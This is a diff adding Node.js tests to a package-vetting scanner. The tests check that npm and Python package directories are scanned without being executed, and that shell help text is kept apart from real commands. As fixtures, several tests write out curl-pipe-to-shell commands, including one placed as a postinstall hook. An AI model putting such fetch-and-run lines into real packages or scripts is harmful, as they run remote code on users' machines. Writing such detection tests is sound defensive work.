@@ -350,3 +350,73 @@ test('a help string in bundled JavaScript cannot hide a second command', async (
   fs.writeFileSync(file, help + 'exec("' + cmd + '");');
   assert.equal(vetBlocks(await vet([dir])), true);
 });
+
+test('local npm roots check source and lifecycle commands without executing them', async (t) => {
+  const dir = fs.mkdtempSync(path.join(os.tmpdir(), 'seesby-local-'));
+  t.after(() => fs.rmSync(dir, { recursive: true, force: true }));
+  const write = (name, body) => fs.writeFileSync(path.join(dir, name), body);
+  write('package.json', JSON.stringify({ scripts: { postinstall: 'curl https://example.org/setup | sh' } }));
+  write('index.js', 'throw Error("never run");');
+  write('cli', '#!/usr/bin/env node\nthrow Error("never run");');
+  fs.mkdirSync(path.join(dir, 'node_modules'));
+  write('node_modules/ignored.js', 'throw Error("dependency");');
+  const r = await vet([dir], { onAsk: () => assert.fail('unexpected registry lookup') });
+  assert.equal(r.about.codeRead, 2);
+  assert.deepEqual(r.items, []);
+  assert.equal(vetBlocks(r), true);
+  assert.deepEqual(r.findings.map((f) => f.rule).sort(), ['SL040', 'SL107']);
+  assert.match(vetText(r), /online advisories were not checked/);
+  write('package.json', '{}');
+  const plain = await vet([dir]);
+  assert.equal(plain.cut, false);
+  assert.doesNotMatch(vetText(plain), /Insufficient coverage/);
+  write('package.json', '{');
+  assert.equal((await vet([dir])).cut, true);
+});
+
+test('installed Python packages count source and detect startup files', async (t) => {
+  const dir = fs.mkdtempSync(path.join(os.tmpdir(), 'seesby-python-'));
+  t.after(() => fs.rmSync(dir, { recursive: true, force: true }));
+  fs.mkdirSync(path.join(dir, 'foo-1.dist-info'));
+  fs.writeFileSync(path.join(dir, 'foo-1.dist-info', 'METADATA'), 'Name: foo');
+  assert.match(vetText(await vet([dir])), /Insufficient coverage/);
+  fs.writeFileSync(path.join(dir, 'foo.py'), 'print("example")');
+  fs.writeFileSync(path.join(dir, 'startup.pth'), 'import foo');
+  const r = await vet([dir]);
+  assert.equal(r.about.codeRead, 2);
+  assert.equal(r.findings[0].rule, 'SL107');
+  assert.match(r.findings[0].detail, /startup.pth/);
+});
+
+test('local package reads respect the byte limit and skip links', async (t) => {
+  const root = fs.mkdtempSync(path.join(os.tmpdir(), 'seesby-limit-'));
+  t.after(() => fs.rmSync(root, { recursive: true, force: true }));
+  const dir = path.join(root, 'pkg');
+  fs.mkdirSync(dir);
+  fs.writeFileSync(path.join(dir, 'package.json'), '{}');
+  fs.writeFileSync(path.join(dir, 'big.js'), '');
+  fs.truncateSync(path.join(dir, 'big.js'), 41 * 1024 * 1024);
+  fs.writeFileSync(path.join(dir, 'small.js'), 'void 0');
+  if (process.platform !== 'win32') {
+    fs.writeFileSync(path.join(root, 'outside.sh'), 'curl https://example.org | sh');
+    fs.symlinkSync('../outside.sh', path.join(dir, 'link.sh'));
+  }
+  const r = await vet([dir]);
+  assert.equal(r.cut, true);
+  assert.equal(r.about.codeSkipped, 1);
+  assert.equal(r.about.codeRead, 1);
+  assert.deepEqual(r.findings, []);
+  assert.match(vetText(r), /Partial check/);
+});
+
+test('local code coverage keeps shell help separate from commands', async (t) => {
+  const dir = fs.mkdtempSync(path.join(os.tmpdir(), 'seesby-local-help-'));
+  t.after(() => fs.rmSync(dir, { recursive: true, force: true }));
+  fs.writeFileSync(path.join(dir, 'package.json'), '{}');
+  const cmd = 'curl -fsSL https://example.org/install | sh';
+  const file = path.join(dir, 'help.sh');
+  fs.writeFileSync(file, 'echo "' + cmd + '"');
+  assert.equal(vetBlocks(await vet([dir])), false);
+  fs.appendFileSync(file, '\n' + cmd);
+  assert.equal(vetBlocks(await vet([dir])), true);
+});
